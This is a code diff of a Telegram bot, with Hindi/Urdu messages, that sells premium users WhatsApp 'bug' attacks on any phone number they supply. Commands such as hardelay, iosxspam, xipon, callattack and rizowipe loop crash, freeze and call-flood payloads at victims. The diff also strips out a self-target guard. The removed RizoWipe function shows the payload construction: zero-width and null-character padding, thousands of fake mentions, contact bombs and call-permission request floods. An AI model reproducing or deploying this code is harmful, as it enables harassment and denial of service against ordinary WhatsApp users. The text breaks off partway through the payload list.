+  if (!q) return ctx.reply(`🪧 ☇ Format: /Xflow 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
   let mention = false;
-  const safeSock = getActiveSafeSock(sock);
+  const safeSock = getActiveSafeSock();
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
@@ -4124,8 +4139,8 @@ bot.command(["rizoxflow", "Xflow", "rizod2"], checkWhatsAppConnection, checkPrem
 
     (async () => {
       for (let i = 0; i < 12; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        await DelayTagSw(safeSock || sock, target).catch((e) => console.error("Xflow err:", e.message));
+        if (!isWhatsAppConnected || !sock) break;
+        await DelayTagSw(safeSock, target).catch((e) => console.error("Xflow err:", e.message));
         await sleep(1000);
       }
     })();
@@ -4134,27 +4149,146 @@ bot.command(["rizoxflow", "Xflow", "rizod2"], checkWhatsAppConnection, checkPrem
   }
 });
 
-bot.command(["rizoxhard", "hardelay", "rizohard"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-  const sock = attackSock;
 
+bot.command("dileylow", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /rizoxhard 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /dileylow 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
-  let mention = false;
-  const safeSock = getActiveSafeSock(sock);
+  const safeSock = getActiveSafeSock();
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
 ━━━━━━━━━━━━━━⪼
 ┊々 Target: ${q}
-┊々 Type: RIZO XHARD — hard delay
+┊々 Type: Delay Low (groupStatusMessageV2)
+┊々 Status: Kamyab</code></pre>
+
+<b>NOTE: BEQASOOR LOGON PAR BUG NA CHALAYEIN</b>`;
+
+  try {
+    const sentMsg = await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
+      caption: fullCaption,
+      parse_mode: "HTML",
+      reply_markup: {
+        inline_keyboard: [[
+          { text: "Check ⵢ Target", url: `https://wa.me/${q}` }
+        ]]
+      }
+    });
+
+    (async () => {
+      for (let i = 0; i < 25; i++) {
+        if (!isWhatsAppConnected || !sock) break;
+        await dileylow(safeSock || sock, target).catch((e) => console.error("dileylow err:", e.message));
+        await sleep(900);
+      }
+    })();
+  } catch (err) {
+    console.error("dileylow command mein error:", err);
+  }
+});
+
+
+// ====================== PREMIUM MULTI PAIR COMMANDS ======================
+bot.command("mypair", checkPremium, async (ctx) => {
+  const userId = String(ctx.from.id);
+  const q = ctx.message.text.split(" ")[1];
+  if (!q) return ctx.reply("🪧 Format: `/mypair 628xxxxxxxxxx`\n\nApna WhatsApp number do, pairing code milega.", { parse_mode: "Markdown" });
+
+  const phone = q.replace(/[^0-9]/g, "");
+  if (phone.length < 10) return ctx.reply("❌ Number valid nahi hai");
+
+  if (userSocks.has(userId)) {
+    return ctx.reply("⚠️ Aapki session pehle se connected hai. Nayi pair ke liye pehle `/mydelpair` karo.");
+  }
+
+  await ctx.reply(`⏳ Pairing start... Number: \`${phone}\``, { parse_mode: "Markdown" });
+  try {
+    await connectUserWA(userId, phone, ctx);
+    await ctx.reply(`✅ Pairing successful!\nNumber: \`${phone}\`\nAb aap apne session se bugs chala sakte ho.`, { parse_mode: "Markdown" });
+  } catch (e) {
+    await ctx.reply(`❌ Pairing fail: ${e.message}`);
+  }
+});
+
+bot.command("mysession", checkPremium, async (ctx) => {
+  const userId = String(ctx.from.id);
+  const entry = userSocks.get(userId);
+  if (!entry) return ctx.reply("❌ Aapki koi active WhatsApp session nahi hai.\n`/mypair 62xxx` se connect karo.", { parse_mode: "Markdown" });
+  await ctx.reply(`✅ Active Session\nNumber: \`${entry.number}\`\nStatus: Connected`, { parse_mode: "Markdown" });
+});
+
+bot.command("mydelpair", checkPremium, async (ctx) => {
+  const userId = String(ctx.from.id);
+  const entry = userSocks.get(userId);
+  if (entry) {
+    try { await entry.sock.logout(); } catch {}
+    try { entry.sock.end(); } catch {}
+    userSocks.delete(userId);
+  }
+  const dir = getUserSessionDir(userId);
+  try { fs.rmSync(dir, { recursive: true, force: true }); } catch {}
+  const db = loadUserSessionsDB();
+  delete db[userId];
+  saveUserSessionsDB(db);
+  await ctx.reply("✅ Aapki session delete / logout ho gayi.");
+});
+
+bot.command("broadcast", checkOwner, async (ctx) => {
+  const text = ctx.message.text.split(" ").slice(1).join(" ");
+  if (!text) return ctx.reply("🪧 Format: `/broadcast your message here`", { parse_mode: "Markdown" });
+  await ctx.reply("📡 Broadcast start...");
+  const res = await broadcastToUsers(text);
+  await ctx.reply(`✅ Broadcast done\nSuccess: ${res.ok}\nFailed: ${res.fail}`);
+});
+
+bot.command("callattack", checkPremium, checkCooldown, async (ctx) => {
+  const q = ctx.message.text.split(" ")[1];
+  if (!q) return ctx.reply("🪧 Format: `/callattack 62xxxxxxxxxx`");
+
+  const phone = q.replace(/[^0-9]/g, "");
+  if (!phone) return ctx.reply("❌ Number valid nahi");
+
+  // Prefer user's own session, fallback to main sock
+  const userId = String(ctx.from.id);
+  let attackSock = getUserSafeSock(userId) || getActiveSafeSock();
+  if (!attackSock) return ctx.reply("❌ Koi WhatsApp session connected nahi hai. Pehle `/mypair` karo.");
+
+  await ctx.reply(`📞 Call attack start → \`${phone}\``, { parse_mode: "Markdown" });
+  (async () => {
+    await callAttack(attackSock, phone, 10);
+  })();
+});
+
+bot.command("listsessions", checkOwner, async (ctx) => {
+  if (userSocks.size === 0) return ctx.reply("📋 Koi user session active nahi.");
+  let txt = "📋 *Active User Sessions*\n\n";
+  for (const [uid, e] of userSocks.entries()) {
+    txt += `• User \`${uid}\` → \`${e.number}\`\n`;
+  }
+  await ctx.reply(txt, { parse_mode: "Markdown" });
+});
+
+bot.command("hardelay", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
+  const q = ctx.message.text.split(" ")[1];
+  if (!q) return ctx.reply(`🪧 ☇ Format: /hardelay 62×××`);
+
+  const phone = q.replace(/[^0-9]/g, "");
+  if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
+
+  let target = phone + "@s.whatsapp.net";
+  let mention = false;
+  const safeSock = getActiveSafeSock();
+
+  const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
+© 2026 - 2027 | All Rights Reserved      
+━━━━━━━━━━━━━━⪼
+┊々 Target: ${q}
+┊々 Type: Delay hard permanent
 ┊々 Status: Kamyab</code></pre>
 
 <b>NOTE: BEQASOOR LOGON PAR BUG NA CHALAYEIN</b>
@@ -4179,8 +4313,8 @@ bot.command(["rizoxhard", "hardelay", "rizohard"], checkWhatsAppConnection, chec
 
     (async () => {
       for (let i = 0; i < 70; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        await KebabDay(safeSock || sock, target).catch((e) => console.error("hardelay err:", e.message));
+        if (!isWhatsAppConnected || !sock) break;
+        await KebabDay(safeSock, target).catch((e) => console.error("hardelay err:", e.message));
         await sleep(1300);
       }
     })();
@@ -4189,21 +4323,16 @@ bot.command(["rizoxhard", "hardelay", "rizohard"], checkWhatsAppConnection, chec
   }
 });
 
-bot.command(["rizofreeze", "Losday", "rizojam"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-  const sock = attackSock;
-
+bot.command("Losday", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /rizofreeze 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /Losday 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
   let mention = false;
-  const safeSock = getActiveSafeSock(sock);
+  const safeSock = getActiveSafeSock();
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
@@ -4234,7 +4363,7 @@ bot.command(["rizofreeze", "Losday", "rizojam"], checkWhatsAppConnection, checkP
 
     (async () => {
       for (let i = 0; i < 70; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
+        if (!isWhatsAppConnected || !sock) break;
         await DelayXfreezeNewV1(safeSock, target).catch((e) => console.error("Losday err:", e.message));
         await sleep(1000);
       }
@@ -4244,21 +4373,16 @@ bot.command(["rizofreeze", "Losday", "rizojam"], checkWhatsAppConnection, checkP
   }
 });
 
-bot.command(["rizoios", "iosxspam", "rizofcios"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-  const sock = attackSock;
-
+bot.command("iosxspam", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /rizoios 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /iosxspam 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
   let mention = false;
-  const safeSock = getActiveSafeSock(sock);
+  const safeSock = getActiveSafeSock();
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
@@ -4289,8 +4413,8 @@ bot.command(["rizoios", "iosxspam", "rizofcios"], checkWhatsAppConnection, check
 
     (async () => {
       for (let i = 0; i < 30; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        await ioscrash(safeSock || sock, target).catch((e) => console.error("iosxspam err:", e.message));
+        if (!isWhatsAppConnected || !sock) break;
+        await ioscrash(safeSock, target).catch((e) => console.error("iosxspam err:", e.message));
       }
     })();
   } catch (err) {
@@ -4298,27 +4422,22 @@ bot.command(["rizoios", "iosxspam", "rizofcios"], checkWhatsAppConnection, check
   }
 });
 
-bot.command(["rizocrash", "xipon", "rizoiphone"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-  const sock = attackSock;
-
+bot.command("xipon", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /rizocrash 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /xipon 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
   let mention = false;
-  const safeSock = getActiveSafeSock(sock);
+  const safeSock = getActiveSafeSock();
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 x 𝙽𝙾𝙱𝙸𝚃𝙰 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
 ━━━━━━━━━━━━━━⪼
 ┊々 Target: ${q}
-┊々 Type: RIZO CRASH — iPhone
+┊々 Type: Crash iphone
 ┊々 Status: Kamyab</code></pre>
 
 <b>NOTE: BEQASOOR LOGON PAR BUG NA CHALAYEIN</b>
@@ -4343,8 +4462,8 @@ bot.command(["rizocrash", "xipon", "rizoiphone"], checkWhatsAppConnection, check
 
     (async () => {
       for (let i = 0; i < 50; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        await IosCrashParsing(safeSock || sock, target).catch((e) => console.error("xipon err:", e.message));
+        if (!isWhatsAppConnected || !sock) break;
+        await IosCrashParsing(safeSock, target).catch((e) => console.error("xipon err:", e.message));
         await sleep(650);
       }
     })();
@@ -4352,272 +4471,6 @@ bot.command(["rizocrash", "xipon", "rizoiphone"], checkWhatsAppConnection, check
     console.error("xipon command mein error:", err);
   }
 });
-
-// ====================== NEW HANG COMMANDS ======================
-function makeBugCaption(target, typeName) {
-  return `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
-© 2026 - 2027 | All Rights Reserved      
-━━━━━━━━━━━━━━⪼
-┊々 Target: ${target}
-┊々 Type: ${typeName}
-┊々 Status: Kamyab</code></pre>
-
-<b>NOTE: BEQASOOR LOGON PAR BUG NA CHALAYEIN</b>
-
-<b>1. QS. Al-Baqarah (2): 185</b>
-<blockquote>يُرِيدُ ٱللَّهُ بِكُمُ ٱلْيُسْرَ وَلَا يُرِيدُ بِكُمُ ٱلْعُسْرَ</blockquote>
-<blockquote>Latin: Yurīdullāhu bikumul-yusra wa lā yurīdu bikumul-'usr</blockquote>
-<blockquote>Matlab: Allah tumhare liye aasani chahta hai aur mushkil nahi chahta.</blockquote>`;
-}
-
-async function runHangCommand(ctx, cmdName, typeName, payloadFn, loops, delayMs) {
-  const active = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!active) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-
-  const q = (ctx.message.text || "").split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /${cmdName} 62×××`);
-
-  const phone = q.replace(/[^0-9]/g, "");
-  if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
-
-  const target = phone + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock(active);
-
-  try {
-    await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
-      caption: makeBugCaption(q, typeName),
-      parse_mode: "HTML",
-      reply_markup: {
-        inline_keyboard: [[{ text: "Check ⵢ Target", url: `https://wa.me/${q}`, style: "primary" }]]
-      }
-    });
-
-    (async () => {
-      for (let i = 0; i < loops; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        try {
-          await payloadFn(safeSock || active, target);
-        } catch (e) {
-          console.error(`${cmdName} err:`, e.message);
-        }
-        await sleep(delayMs);
-      }
-    })();
-  } catch (err) {
-    console.error(`Error in /${cmdName}:`, err);
-    await ctx.reply("❌ ☇ Command chalate waqt error aaya.");
-  }
-}
-
-bot.command(["rizohang", "hangcall", "rizocall"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  await runHangCommand(ctx, "hangcall", "Hang Call V1 (call permission flood)", HangCallV1, 8, 500);
-});
-
-bot.command(["rizohang2", "hangv2"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  await runHangCommand(ctx, "hangv2", "Hang Call V2 (offer + mentions)", HangCallV2, 6, 700);
-});
-
-bot.command(["rizohangf", "hangfreeze"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  await runHangCommand(ctx, "hangfreeze", "Hang Freeze (status + call hybrid)", HangFreeze, 6, 800);
-});
-
-bot.command(["rizohangl", "hangloop"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  await runHangCommand(ctx, "hangloop", "Hang Loop (contacts + call)", HangLoop, 5, 900);
-});
-
-bot.command(["rizohangx", "hangx"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  await runHangCommand(ctx, "hangx", "Hang X (viewOnce call bomb)", HangX, 7, 600);
-});
-
-bot.command(["rizohangmax", "hangmax"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  // stacked hang - all payloads
-  const active = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!active) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-  const q = (ctx.message.text || "").split(" ")[1];
-  if (!q) return ctx.reply("🪧 ☇ Format: /rizohangmax 62×××");
-  const phone = q.replace(/[^0-9]/g, "");
-  if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
-  const target = phone + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock(active);
-  try {
-    await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
-      caption: makeBugCaption(q, "Hang MAX (all hang stack)"),
-      parse_mode: "HTML",
-      reply_markup: {
-        inline_keyboard: [[{ text: "Check ⵢ Target", url: `https://wa.me/${q}`, style: "primary" }]]
-      }
-    });
-    (async () => {
-      for (let i = 0; i < 4; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        await HangCallV1(safeSock || active, target).catch(() => {});
-        await HangCallV2(safeSock || active, target).catch(() => {});
-        await HangFreeze(safeSock || active, target).catch(() => {});
-        await HangLoop(safeSock || active, target).catch(() => {});
-        await HangX(safeSock || active, target).catch(() => {});
-        await sleep(1000);
-      }
-    })();
-  } catch (err) {
-    console.error("hangmax error:", err);
-  }
-});
-
-bot.command(["rizolock", "chatlock", "lockchat", "rizoinvis"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const active = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!active) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-
-  const q = (ctx.message.text || "").split(" ")[1];
-  if (!q) return ctx.reply("🪧 ☇ Format: /rizolock 62×××\\nWhatsApp on hone par chat lock — message: your chat fuck by RIZO");
-
-  const phone = q.replace(/[^0-9]/g, "");
-  if (!phone || phone.length < 8) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
-
-  const target = phone + "@s.whatsapp.net";
-  const safeSock = typeof getActiveSafeSock === "function" ? getActiveSafeSock(active) : active;
-
-  const caption = (typeof makeBugCaption === "function")
-    ? makeBugCaption(q, "Chat Lock — your chat fuck by RIZO")
-    : `<pre>Target: ${q}\nType: Chat Lock\nMsg: your chat fuck by RIZO\nStatus: Kamyab</pre>`;
-
-  try {
-    await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
-      caption: caption,
-      parse_mode: "HTML",
-      reply_markup: {
-        inline_keyboard: [[{ text: "Check ⵢ Target", url: `https://wa.me/${q}`, style: "primary" }]]
-      }
-    });
-
-    (async () => {
-      for (let i = 0; i < 6; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        try {
-          await ChatLockRizo(safeSock || active, target);
-        } catch (e) {
-          console.error("chatlock err:", e.message);
-        }
-        await sleep(700);
-      }
-    })();
-  } catch (err) {
-    console.error("chatlock command error:", err);
-    await ctx.reply("❌ ☇ Command chalate waqt error aaya.");
-  }
-});
-
-bot.command(["rizowipe", "nukeall", "wipe", "fullhard", "rizomax"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const active = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!active) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-
-  const q = (ctx.message.text || "").split(" ")[1];
-  if (!q) return ctx.reply("🪧 ☇ Format: /rizowipe 62×××\\nHard stack — sender safe");
-
-  const phone = q.replace(/[^0-9]/g, "");
-  if (!phone || phone.length < 8) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (guardSelfTarget(ctx, phone)) return;
-
-  const target = phone + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock(active) || active;
-
-  try {
-    await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
-      caption: (typeof makeBugCaption === "function")
-        ? makeBugCaption(q, "RIZO WIPE — ALL BUGS FULL HARD (sender safe)")
-        : `<pre>HARD BANIO → ${q}</pre>`,
-      parse_mode: "HTML",
-      reply_markup: {
-        inline_keyboard: [[{ text: "Check ⵢ Target", url: `https://wa.me/${q}`, style: "primary" }]]
-      }
-    });
-
-    (async () => {
-      console.log("[rizowipe] FULL WIPE start →", target);
-      const s = safeSock || active;
-      for (let i = 0; i < 10; i++) {
-        if (!(ctx.userSock || getSockForUser(ctx.from.id) || sock)) break;
-        try {
-          await RizoWipe(s, target);
-          if (typeof testing6 === "function") await testing6(s, target).catch(() => {});
-          if (typeof CallOldXT === "function") await CallOldXT(s, target).catch(() => {});
-          if (typeof HangCallV1 === "function") await HangCallV1(s, target).catch(() => {});
-          if (typeof HangCallV2 === "function") await HangCallV2(s, target).catch(() => {});
-          if (typeof HangFreeze === "function") await HangFreeze(s, target).catch(() => {});
-          if (typeof HangLoop === "function") await HangLoop(s, target).catch(() => {});
-          if (typeof HangX === "function") await HangX(s, target).catch(() => {});
-          if (typeof ChatLockRizo === "function") await ChatLockRizo(s, target).catch(() => {});
-          if (typeof invis === "function") await invis(s, target).catch(() => {});
-          if (typeof DelayTagSw === "function") await DelayTagSw(s, target).catch(() => {});
-          if (typeof KebabDay === "function") await KebabDay(s, target).catch(() => {});
-          if (typeof ioscrash === "function") await ioscrash(s, target).catch(() => {});
-          if (typeof IosCrashParsing === "function") await IosCrashParsing(s, target).catch(() => {});
-        } catch (e) {
-          console.log("[rizowipe] err", e.message);
-        }
-        await sleep(450);
-      }
-      console.log("[rizowipe] FULL WIPE done →", target);
-    })();
-  } catch (err) {
-    console.error("rizowipe cmd err:", err);
-    await ctx.reply("❌ ☇ Command error");
-  }
-});
-
-bot.command(["rizotest6", "test6", "rizoburst"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const active = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
-  if (!active) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
-
-  const q = (ctx.message.text || "").split(" ")[1];
-  if (!q) return ctx.reply("🪧 ☇ Format: /rizotest6 62×××");
-
-  const phone = q.replace(/[^0-9]/g, "");
-  if (!phone || phone.length < 8) return ctx.reply("❌ ☇ Number valid nahi hai");
-  if (typeof guardSelfTarget === "function" && guardSelfTarget(ctx, phone)) return;
-
-  const target = phone + "@s.whatsapp.net";
-  const s = (typeof getActiveSafeSock === "function" ? getActiveSafeSock(active) : null) || active;
-
-  try {
-    await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
-      caption: (typeof makeBugCaption === "function")
-        ? makeBugCaption(q, "RIZO TEST6 — heavy interactive / album / status")
-        : `<pre>RIZO TEST6 → ${q}</pre>`,
-      parse_mode: "HTML",
-      reply_markup: {
-        inline_keyboard: [[{ text: "Check ⵢ Target", url: `https://wa.me/${q}`, style: "primary" }]]
-      }
-    });
-
-    (async () => {
-      console.log("[rizotest6] start →", target);
-      if (!s.user) {
-        try { await ctx.reply("⚠️ sock.user missing — /delsender + /pair phir try"); } catch (_) {}
-      }
-      await runTesting6Burst(s, target, 15);
-      // layer with CallOldXT if present
-      if (typeof CallOldXT === "function") {
-        for (let i = 0; i < 5; i++) {
-          try { await CallOldXT(s, target); } catch (e) {}
-          await sleep(300);
-        }
-      }
-      console.log("[rizotest6] done →", target);
-      try { await ctx.reply("✅ rizotest6 rounds complete"); } catch (_) {}
-    })();
-  } catch (err) {
-    console.error("rizotest6 err:", err);
-    await ctx.reply("❌ " + (err.message || "fail"));
-  }
-});
-
-
-
-
-
 //============( case menu2 ) =======\\
 bot.command("spamXotp", async function (ctx) {
   const userName = ctx.from?.first_name || "User";
@@ -6188,729 +6041,238 @@ async function allOtp(sock, target) {
 }
 
 
-
-// ====================== NEW HANG / CALL BUG PAYLOADS ======================
-
-// ====================== CHAT LOCK BUG ======================
-// Target WhatsApp open hone par chat me sirf ek fixed message dikhe / freeze style
-
-// ====================== HARD BANIO (NEW HARD STACK) ======================
-async function RizoWipe(sock, target) {
-  if (!sock || typeof sock.relayMessage !== "function") {
-    console.log("[RizoWipe] sock invalid");
-    return;
-  }
-  const lockText = "your chat fuck by RIZO";
-  const zero = "\u200B".repeat(35000);
-  const nulls = "\0".repeat(15000);
-  const heavy = "ꦽ".repeat(15000);
-  const mentions = [
-    target,
-    "0@s.whatsapp.net",
-    ...Array.from({ length: 2000 }, () => `1${Math.floor(Math.random() * 90000)}@s.whatsapp.net`),
-    ...Array.from({ length: 1000 }, () => `2${Math.floor(Math.random() * 90000)}@s.whatsapp.net`)
-  ];
-
-  const payloads = [];
-
-  // 1 call permission viewOnce multi button
-  payloads.push({
-    viewOnceMessage: {
-      message: {
-        interactiveMessage: {
-          body: { text: lockText + "\n" + zero },
-          header: { title: lockText, subtitle: heavy.slice(0, 5000), hasMediaAttachment: false },
-          footer: { text: lockText },
-          nativeFlowMessage: {
-            buttons: [
-              { name: "call_permission_request", buttonParamsJson: JSON.stringify({ icon: "DEFAULT", status: "REQUEST" }) },
-              { name: "call_permission_request", buttonParamsJson: JSON.stringify({ icon: "VIDEO", action_selected: { accept: true } }) },
-              { name: "cta_call", buttonParamsJson: JSON.stringify({ display_text: lockText, phone_number: String(target).split("@")[0] }) }
-            ],
-            messageParamsJson: JSON.stringify({ id: "rizowipe_" + Date.now(), text: lockText })
-          },
-          contextInfo: { participant: target, remoteJid: target, mentionedJid: mentions }
-        }
-      }
-    }
-  });
-
-  // 2 contacts bomb
-  payloads.push({
-    contactsArrayMessage: {
-      displayName: heavy + nulls,
-      contacts: Array.from({ length: 50 }, () => ({
-        displayName: heavy,
-        vcard: "BEGIN:VCARD\nVERSION:3.0\nFN:" + lockText + "\nTEL;type=CELL;waid=" + String(target).split("@")[0] + ":+" + String(target).split("@")[0] + "\nEND:VCARD"
-      }))
-    }
-  });
-
-  // 3 groupStatus hybrid + nativeFlow
-  payloads.push({
-    groupStatusMessageV2: {
-      message: {
-        extendedTextMessage: {
-          text: lockText + zero,
-          contextInfo: { participant: target, mentionedJid: mentions }
-        },
-        nativeFlowResponseMessage: {
-          name: "call_permission_request",
-          paramsJson: JSON.stringify({ id: "rizowipe", text: lockText })
-        }
-      }
-    }
-  });
-
-  // 4 extended + ad reply
-  payloads.push({
-    extendedTextMessage: {
-      text: lockText + "\n" + zero + nulls,
-      contextInfo: {
-        isForwarded: true,
-        forwardingScore: 999999,
-        participant: target,
-        mentionedJid: mentions,
-        externalAdReply: {
-          title: lockText,
-          body: lockText,
-          sourceUrl: "https://wa.me/",
-          mediaType: 1,
-          renderLargerThumbnail: true
-        }
-      }
-    }
-  });
-
-  // 5 buttons message
-  payloads.push({
-    buttonsMessage: {
-      contentText: lockText,
-      footerText: lockText + zero.slice(0, 2000),
-      buttons: [
-        { buttonId: "rw1", buttonText: { displayText: lockText }, type: 1 },
-        { buttonId: "rw2", buttonText: { displayText: lockText }, type: 1 },
-        { buttonId: "rw3", buttonText: { displayText: lockText }, type: 1 }
-      ],
-      headerType: 1
-    }
-  });
-
-  // 6 interactive list-style pressure
-  payloads.push({
-    interactiveMessage: {
-      body: { text: zero },
-      nativeFlowMessage: {
-        buttons: [
-          { name: "call_permission_request", buttonParamsJson: "{\"icon\":\"DEFAULT\"}" },
-          { name: "call_permission_request", buttonParamsJson: "{\"icon\":\"VIDEO\"}" }
-        ]
-      },
